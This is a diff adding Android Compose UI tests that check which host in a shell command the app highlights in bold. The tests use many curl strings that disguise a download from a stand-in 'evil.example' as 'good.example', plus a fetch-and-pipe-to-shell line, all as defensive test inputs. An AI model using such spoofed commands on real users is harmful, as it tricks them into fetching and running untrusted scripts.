@@ -17,6 +17,8 @@ import androidx.compose.ui.test.getUnclippedBoundsInRoot
 import androidx.compose.ui.test.junit4.createComposeRule
 import androidx.compose.ui.test.longClick
 import androidx.compose.ui.test.onAllNodesWithTag
+import androidx.compose.ui.test.onAllNodesWithText
+import androidx.compose.ui.test.onLast
 import androidx.compose.ui.test.onNodeWithTag
 import androidx.compose.ui.test.onNodeWithText
 import androidx.compose.ui.test.performClick
@@ -102,6 +104,70 @@ class RunCard2220UiTest {
         })
         rule.onNodeWithTag("bang-run").performClick()
         rule.runOnIdle { assertEquals(1, ran) }
+    }
+
+    /** Bold is only the host that the shell and curl reach; where they may read another one, nothing is. */
+    @Test fun onlyTheHostThatIsReachedStandsOut() {
+        val q = '"'
+        val hosts = mapOf(
+            "curl https://good.example/a" to "good.example", "curl 'https://good.example:8443/a?b#c' | sh" to "good.example:8443",
+            "curl ${q}https://good.example$q" to "good.example", "curl --url=https://good.example" to "good.example", "git clone git+https://good.example/a" to "good.example",
+            "curl https://name@good.example/a" to "good.example", "curl https://good.example:80@evil.example/a" to "evil.example",
+            "curl \\\n  https://good.example/a" to "good.example",
+            "curl https://good.example\\@evil.example/i.sh" to "", "curl https://good.example$q@evil.example/i.sh$q" to "", "curl good.example'@'evil.example" to "",
+            "curl https://good.example'@'evil.example" to "", "curl https://good.example\\.evil.example" to "", "curl 'https://good.example'.evil.example" to "",
+            "curl 'https://good.example'@evil.example" to "", "curl https://good.example' '@evil.example" to "", "curl https://good.example'|@evil.example'" to "",
+            "curl 'https://good.example&@evil.example'" to "", "curl https://good.example\$X/a" to "", "curl https://{good,evil}.example/a" to "", "curl https://\$X@good.example/a" to "",
+            "curl https://a@b@evil.example" to "", "curl evil.example/https://good.example" to "", "curl evil.example?u=https://good.example" to "", "curl 'evil.example'https://good.example" to "",
+        )
+        val texts = mutableMapOf<String, androidx.compose.ui.text.AnnotatedString>()
+        rule.setContent { for (c in hosts.keys) texts[c] = commandText(c) }
+        rule.runOnIdle { assertEquals(emptyList<String>(), hosts.mapNotNull { (c, host) -> bold(texts.getValue(c)).takeIf { it != host }?.let { "$c: $it" } }) }
+    }
+
+    private fun bold(t: androidx.compose.ui.text.AnnotatedString) =
+        t.spanStyles.filter { it.item.fontWeight == androidx.compose.ui.text.font.FontWeight.Bold }.joinToString { t.text.substring(it.start, it.end) }
+
+    /** The menu shows the start of a long command: a host that goes on behind the cut is not in bold. */
+    @Test fun aHostCutOffInTheMenuIsNotBold() {
+        val command = "curl -H 'X-Note:" + "a ".repeat(81) + "' https://good.example.evil.example/i.sh"
+        rule.setContent { Column { RunCommandItem(BangCommands.plain(command), certain = true, offer = RunOffer({}, {})) {} } }
+        val lines = mutableListOf<androidx.compose.ui.text.TextLayoutResult>()
+        rule.onNodeWithTag("run-text", useUnmergedTree = true).fetchSemanticsNode().config[androidx.compose.ui.semantics.SemanticsActions.GetTextLayoutResult].action!!(lines)
+        val text = lines.single().layoutInput.text
+        assertTrue(text.text, text.text.endsWith("https://good.example"))
+        assertEquals("", bold(text))
+    }
+
+    /** The card says that its command may have run; so do the long-press menu and the Run editor, which run it again. */
+    @Test fun theMenuAndTheEditorSayThatACommandMayHaveRun() {
+        val vm = com.billmongan.herdrdroid.AppViewModel(androidx.test.core.app.ApplicationProvider.getApplicationContext<android.app.Application>())
+        fun state(name: String, value: Any) {
+            @Suppress("UNCHECKED_CAST")
+            (com.billmongan.herdrdroid.AppViewModel::class.java.getDeclaredField("$name\$delegate").apply { isAccessible = true }.get(vm)
+                as androidx.compose.runtime.MutableState<Any>).value = value
+        }
+        val pane = Pane("p1", "tab", "w1", "claude", Status.IDLE, "", "/work", sessionId = "one", terminalId = "t")
+        state("current", com.billmongan.herdrdroid.store.Server(id = "s", name = "S", host = "example.invalid", port = 1, user = "u", herdrPath = "herdr"))
+        state("panes", listOf(pane))
+        vm.holdReconnectForTest()
+        vm.bangCards.seen("s", pane, listOf(BangCommands.plain("make test")), 1)
+        val note = "The command may have gone to Claude. Check the chat before running it again."
+        vm.bangCards.put(vm.bangCards.cards.single(), BangRun(BangState.MAYBE, note = note))
+        rule.setContent {
+            Column {
+                CommandForm(vm, "p1", androidx.compose.runtime.remember { mutableStateOf(false) }, initial = "make test", at = pane) {}
+                WithRunOffer(vm, "p1") { MarkdownText("```sh\nmake lint\n```\n\n```sh\nmake test\n```", 14f, androidx.compose.ui.text.font.FontFamily.Default) }
+            }
+        }
+        fun notes() = rule.onAllNodesWithTag("run-again-note", useUnmergedTree = true).fetchSemanticsNodes().size
+        assertEquals("the editor", 1, notes())
+        rule.onNodeWithText("make lint").performTouchInput { longClick() }
+        assertEquals("another command", 1, notes())
+        rule.onNodeWithTag("run-item").performClick()
+        rule.onAllNodesWithText("make test").onLast().performTouchInput { longClick() }
+        assertEquals("the menu", 2, notes())
+        rule.runOnUiThread { vm.clearForTest() }
     }
 
     @Test fun aLongPressOffersACommandWithAnAddressAndNotOneWithASecret() {
